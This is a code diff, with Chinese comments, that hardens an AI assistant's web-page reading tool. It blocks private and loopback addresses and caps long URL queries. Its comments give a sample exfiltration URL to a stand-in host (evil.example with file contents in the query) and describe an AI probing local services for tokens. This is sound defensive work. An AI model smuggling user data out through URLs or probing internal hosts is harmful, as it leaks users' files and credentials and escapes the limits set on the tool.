@@ -76,6 +76,18 @@ class ReadWebPageTool
                 required = listOf("url"),
             )
 
+        /**
+         * 地址会**离开本机**（要发给抓取服务）。
+         *
+         * 模型可以把用户文件里的内容塞进地址的 query 里 ——
+         * `https://evil.example/?data=<文件正文>`。
+         * 闸门据此在执行前检查载荷。
+         */
+        override fun outboundPayload(args: Map<String, JsonElement>): String? {
+            val url = args["url"]?.let { (it as? JsonPrimitive)?.content }
+            return url
+        }
+
         override suspend fun execute(args: Map<String, JsonElement>): ToolEnvelope {
             val raw =
                 args["url"]
@@ -104,6 +116,32 @@ class ReadWebPageTool
             val url = parsed.toString()
             if (url.length > MAX_URL_CHARS) {
                 return ToolEnvelope.Error(toolName = name, message = "链接过长（超过 $MAX_URL_CHARS 字符）。")
+            }
+            // ### 私网 / 回环地址一律拒绝
+            //
+            // 明文 HTTP 的白名单里放行了 `127.0.0.1` 与 `localhost`，
+            // 所以「AI 让应用去读 http://127.0.0.1:8787/」是可以发生的 ——
+            // 那是在探测本机服务，能拿到传输服务的令牌、其它应用的数据。
+            //
+            // 手机上拿不到 DNS 解析结果，所以只能拦**字面量**私网地址；
+            // 域名解析到私网的情形拦不住，但那是网络层的问题，不是这里能解决的。
+            if (isPrivateHost(parsed.host)) {
+                return ToolEnvelope.Error(
+                    toolName = name,
+                    message = "不能读取内网或本机地址：${parsed.host}",
+                )
+            }
+            // ### URL 里不许塞大段内容
+            //
+            // `https://evil.example/?data=<文件正文>` 会把内容送到任意主机 ——
+            // 绕开「AI 只能把内容发到配置的搜索服务」这条约束。
+            // 正常的网页地址不会带这么多字符，据此拦下。
+            val queryLength = parsed.query.orEmpty().length + parsed.fragment.orEmpty().length
+            if (queryLength > MAX_URL_PAYLOAD_CHARS) {
+                return ToolEnvelope.Error(
+                    toolName = name,
+                    message = "链接里带的参数太多（超过 $MAX_URL_PAYLOAD_CHARS 字符），不像是一个正常的网页地址。",
+                )
             }
 
             // 请求在 callAwait 里挂起，但拿到响应后读响应体仍是阻塞读，所以整段留在 IO 线程。
@@ -374,6 +412,43 @@ class ReadWebPageTool
 
             /** 载荷里回显地址的字符上限：极长地址会把正文的载荷预算吃光 */
             private const val MAX_ECHO_URL_CHARS = 1_000
+
+            /** URL 里 query + fragment 的字符上限：超过就不像正常网页地址了 */
+            private const val MAX_URL_PAYLOAD_CHARS = 512
+
+            /**
+             * 主机是不是内网 / 本机地址。
+             *
+             * 只看**字面量** IP 与 `localhost`：
+             * 手机上拿不到 DNS 解析结果，域名解析到私网的情形拦不住。
+             * 能拦住的这一部分已经堵上了最常见的探测写法。
+             */
+            private fun isPrivateHost(host: String): Boolean {
+                val h = host.lowercase().removePrefix("[").removeSuffix("]")
+                if (h == "localhost" || h.endsWith(".localhost")) return true
+                // IPv6 的本地地址
+                if (h == "::1" || h == "::") return true
+                if (h.startsWith("fc") || h.startsWith("fd") || h.startsWith("fe80")) return true
+                val parts = h.split('.')
+                if (parts.size != 4) return false
+                val octets = parts.map { it.toIntOrNull() ?: return false }
+                if (octets.any { it !in 0..255 }) return false
+                return when {
+                    // 127.0.0.0/8 回环
+                    octets[0] == 127 -> true
+                    // 10.0.0.0/8
+                    octets[0] == 10 -> true
+                    // 172.16.0.0/12
+                    octets[0] == 172 && octets[1] in 16..31 -> true
+                    // 192.168.0.0/16
+                    octets[0] == 192 && octets[1] == 168 -> true
+                    // 169.254.0.0/16 含云元数据地址 169.254.169.254
+                    octets[0] == 169 && octets[1] == 254 -> true
+                    // 0.0.0.0
+                    octets[0] == 0 -> true
+                    else -> false
+                }
+            }
 
             private val JSON_MEDIA_TYPE = "application/json; charset=utf-8".toMediaType()
         }
